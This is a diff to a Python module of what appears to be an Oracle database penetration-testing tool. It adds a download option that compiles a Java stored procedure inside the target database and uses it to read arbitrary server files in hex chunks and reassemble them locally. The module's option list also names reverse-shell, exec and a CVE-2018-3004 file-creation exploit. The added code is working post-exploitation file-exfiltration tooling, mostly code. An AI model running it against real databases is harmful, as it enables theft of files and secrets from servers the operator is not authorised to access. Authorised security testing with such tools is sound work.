@@ -147,6 +147,43 @@ CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSUploadFile" AS
 		self.SOURCE_UPLOAD_CREATE_FUNCTION = "CREATE OR REPLACE FUNCTION osupload (p_path IN VARCHAR2, p_hex IN VARCHAR2, p_trunc IN NUMBER) RETURN VARCHAR2 AS LANGUAGE JAVA NAME 'OSUploadFile.append (java.lang.String, java.lang.String, int) return java.lang.String';"
 		self.SOURCE_DROP_UPLOAD_CLASS = "DROP JAVA SOURCE \"OSUploadFile\""
 		self.SOURCE_DROP_UPLOAD_FUNCTION = "DROP FUNCTION osupload"
+		# Download a remote file with java.io (runs inside the JVM; no OS command). The file is read
+		# in chunks with RandomAccessFile (seek+readFully) and returned hex-encoded (hex needs no
+		# library, so it works from Oracle 11.1's Java 1.5 to 21c). Python loops until "" (EOF).
+		self.SOURCE_DOWNLOAD_CLASS = r"""
+CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSDownloadFile" AS
+  import java.io.*;
+  public class OSDownloadFile {
+	public static String read(String path, int offset, int length) {
+	  try {
+		RandomAccessFile raf = new RandomAccessFile(path, "r");
+		long len = raf.length();
+		if (offset >= len) { raf.close(); return ""; }
+		int toRead = (int) Math.min((long) length, len - (long) offset);
+		byte[] buf = new byte[toRead];
+		raf.seek((long) offset);
+		raf.readFully(buf);
+		raf.close();
+		StringBuffer sb = new StringBuffer();
+		for (int i = 0; i < buf.length; i++) {
+		  String h = Integer.toHexString(buf[i] & 0xFF);
+		  if (h.length() == 1) { sb.append('0'); }
+		  sb.append(h);
+		}
+		return sb.toString();
+	  } catch (Exception ex) {
+		return "Exception: " + ex.getMessage();
+	  }
+	}
+  }"""
+		self.SOURCE_DOWNLOAD_RAW_CREATE_FUNCTION = "CREATE OR REPLACE FUNCTION osdownload_raw (p_path IN VARCHAR2, p_offset IN NUMBER, p_length IN NUMBER) RETURN VARCHAR2 AS LANGUAGE JAVA NAME 'OSDownloadFile.read (java.lang.String, int, int) return java.lang.String';"
+		# Return a CLOB (not VARCHAR2): the per-chunk hex is up to 32000 chars and would overflow the
+		# VARCHAR2 return buffer of a direct callfunc (ORA-06502). TO_CLOB('') is NULL -> signals EOF.
+		self.SOURCE_DOWNLOAD_CREATE_FUNCTION = "CREATE OR REPLACE FUNCTION osdownload (p_path IN VARCHAR2, p_offset IN NUMBER, p_length IN NUMBER) RETURN CLOB AS BEGIN RETURN TO_CLOB(osdownload_raw(p_path, p_offset, p_length)); END;"
+		self.SOURCE_DOWNLOAD_EXEC = "select osdownload('{0}', {1}, {2}) from dual"
+		self.SOURCE_DROP_DOWNLOAD_CLASS = "DROP JAVA SOURCE \"OSDownloadFile\""
+		self.SOURCE_DROP_DOWNLOAD_RAW = "DROP FUNCTION osdownload_raw"
+		self.SOURCE_DROP_DOWNLOAD_FUNCTION = "DROP FUNCTION osdownload"
 		self.LINUX_CMD_ERROR = 'No such file or directory'
 		self.JAVA_SESSION_CLEARED = "Java session state cleared"
 		
@@ -343,6 +380,89 @@ CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSUploadFile" AS
 		self.deleteClassAndFunctionToUpload()
 		if ok == True:
 			self.args['print'].goodNews("Uploaded `{0}` ({1} bytes) to `{2}` on the {3} server".format(localPath, total, remotePath, self.args['server']))
+		return ok
+
+	def createClassAndFunctionToDownload(self):
+		'''
+		CREATE AND COMPILE the OSDownloadFile JAVA CLASS and the function to call it
+		'''
+		logging.info("Create and compile the java class to download files")
+		status = self.__execPLSQL__(self.SOURCE_DOWNLOAD_CLASS)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create and compile the java class: {0}".format(self.cleanError(status)))
+			return status
+		status = self.__execPLSQL__(self.SOURCE_DOWNLOAD_RAW_CREATE_FUNCTION)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create function to call java: {0}".format(self.cleanError(status)))
+			return status
+		status = self.__execPLSQL__(self.SOURCE_DOWNLOAD_CREATE_FUNCTION)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create function to call java: {0}".format(self.cleanError(status)))
+			return status
+		return True
+
+	def deleteClassAndFunctionToDownload(self):
+		'''
+		Delete the OSDownloadFile JAVA CLASS and the created functions
+		'''
+		logging.info("Delete the PL/SQL functions and java class created for download")
+		status = self.__execPLSQL__(self.SOURCE_DROP_DOWNLOAD_FUNCTION)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the function: {0}".format(self.cleanError(status)))
+		status = self.__execPLSQL__(self.SOURCE_DROP_DOWNLOAD_RAW)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the function: {0}".format(self.cleanError(status)))
+		status = self.__execPLSQL__(self.SOURCE_DROP_DOWNLOAD_CLASS)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the class: {0}".format(self.cleanError(status)))
+			return status
+		return True
+
+	def downloadFile(self, remotePath, localPath):
+		'''
+		Download a remote file to localPath using java.io (no OS command).
+		The file is read in hex-encoded chunks via bound parameters (callfunc), looping until EOF.
+		Returns True on success, else False/Exception.
+		'''
+		status = self.createClassAndFunctionToDownload()
+		if status != True:
+			self.args['print'].badNews("Impossible to use the JAVA library to download a file: {0}".format(str(status)))
+			return status
+		CHUNK = 16000  # bytes per call => 32000 hex chars (per-chunk), returned as a CLOB
+		escapedPath = remotePath.replace("'", "''")
+		content = bytearray()
+		ok = True
+		offset = 0
+		while True:
+			data = self.__execQuery__(query=self.SOURCE_DOWNLOAD_EXEC.format(escapedPath, offset, CHUNK),ld=[])
+			if isinstance(data, Exception):
+				ok = False
+				self.args['print'].badNews("Impossible to download the file `{0}`: {1}".format(remotePath, self.cleanError(data)))
+				break
+			if data[0][0] == None:
+				break  # EOF: osdownload_raw returned "" and TO_CLOB('') is NULL
+			hexChunk = data[0][0].read()
+			if hexChunk.startswith('Exception'):
+				ok = False
+				self.args['print'].badNews("Download failed at offset {0}: {1}".format(offset, hexChunk))
+				break
+			try:
+				content += bytes.fromhex(hexChunk)
+			except ValueError:
+				ok = False
+				self.args['print'].badNews("Unexpected non-hex response while downloading `{0}`".format(remotePath))
+				break
+			offset += CHUNK
+		self.deleteClassAndFunctionToDownload()
+		if ok == True:
+			try:
+				localFile = open(localPath, 'wb')
+				localFile.write(content)
+				localFile.close()
+			except Exception as e:
+				self.args['print'].badNews("Downloaded the file but impossible to write it locally to `{0}`: {1}".format(localPath, str(e)))
+				return False
+			self.args['print'].goodNews("Downloaded `{0}` ({1} bytes) from the {2} server to `{3}`".format(remotePath, len(content), self.args['server'], localPath))
 		return ok
 
 	def __runOSCmd__ (self, cmd, printResponse=True, retryNb=1):
@@ -551,7 +671,7 @@ def runjavaModule(args):
 	Run the JAVA module
 	'''
 	status = True
-	if checkOptionsGivenByTheUser(args,["test-module", "shell", "reverse-shell", "exec", "ls", "upload", "create-file-CVE-2018-3004"]) == False : return EXIT_MISS_ARGUMENT
+	if checkOptionsGivenByTheUser(args,["test-module", "shell", "reverse-shell", "exec", "ls", "upload", "download", "create-file-CVE-2018-3004"]) == False : return EXIT_MISS_ARGUMENT
 	java = Java(args)
 	status = java.connection(stopIfError=True)
 	if args['test-module'] == True :
@@ -572,6 +692,10 @@ def runjavaModule(args):
 	if args['upload'] != None:
 		args['print'].title("Upload `{0}` to `{1}` on the {2} server (java.io)".format(args['upload'][0],args['upload'][1],args['server']))
 		status = java.uploadFile(localPath=args['upload'][0], remotePath=args['upload'][1])
+	#Option 1d: download a remote file with java.io (no OS command executed)
+	if args['download'] != None:
+		args['print'].title("Download `{0}` from the {1} server to `{2}` (java.io)".format(args['download'][0],args['server'],args['download'][1]))
+		status = java.downloadFile(remotePath=args['download'][0], localPath=args['download'][1])
 	#Option 2: shell
 	if args['shell'] == True:
 		args['print'].title("Try to give you a pseudo shell to the {0} server".format(args['server']))
